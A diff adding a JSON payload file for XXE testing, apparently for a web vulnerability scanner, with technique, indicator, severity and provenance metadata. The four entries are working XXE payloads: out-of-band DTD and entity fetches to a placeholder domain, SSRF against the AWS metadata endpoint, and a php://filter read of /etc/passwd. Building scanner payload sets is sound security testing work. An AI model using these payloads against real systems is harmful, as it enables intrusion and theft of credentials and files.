@@ -1,0 +1,37 @@
+{
+  "category": "xxe",
+  "entries": [
+    {
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % ext SYSTEM \"http://{{OOB_DOMAIN}}/{{OOB_TOKEN}}.dtd\"> %ext;]><r>x</r>",
+      "kind": "xml_body", "technique": "oob-parameter-entity",
+      "indicators": ["OOB interaction fetching the external DTD"],
+      "severity": "high", "confidence": "firm", "mode": "probe",
+      "owasp": "A05:2021", "cwe": 611, "tags": ["xxe", "oob", "blind"],
+      "provenance": [{"source": "curated", "ref": "PortSwigger - Blind XXE with out-of-band interaction via parameter entities"}]
+    },
+    {
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"http://{{OOB_DOMAIN}}/{{OOB_TOKEN}}\">]><r>&xxe;</r>",
+      "kind": "xml_body", "technique": "oob-external-entity",
+      "indicators": ["OOB HTTP interaction"],
+      "severity": "high", "confidence": "firm", "mode": "probe",
+      "owasp": "A05:2021", "cwe": 611, "tags": ["xxe", "oob"],
+      "provenance": [{"source": "curated", "ref": "PortSwigger - Blind XXE"}]
+    },
+    {
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"http://169.254.169.254/latest/meta-data/\">]><r>&xxe;</r>",
+      "kind": "xml_body", "technique": "xxe-ssrf-imds",
+      "indicators": ["ami-id", "instance-id"],
+      "severity": "critical", "confidence": "firm", "mode": "aggressive",
+      "owasp": "A05:2021", "cwe": 611, "tags": ["xxe", "ssrf", "aws"],
+      "provenance": [{"source": "curated", "ref": "PortSwigger - Exploiting XXE to perform SSRF"}]
+    },
+    {
+      "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\">]><r>&xxe;</r>",
+      "kind": "xml_body", "technique": "php-filter-exfil",
+      "indicators": ["base64 blob decoding to root:x:"],
+      "severity": "high", "confidence": "tentative", "mode": "aggressive",
+      "owasp": "A05:2021", "cwe": 611, "tags": ["xxe", "lfi", "php"],
+      "provenance": [{"source": "curated", "ref": "HackTricks XXE - php://filter wrapper"}]
+    }
+  ]
+}
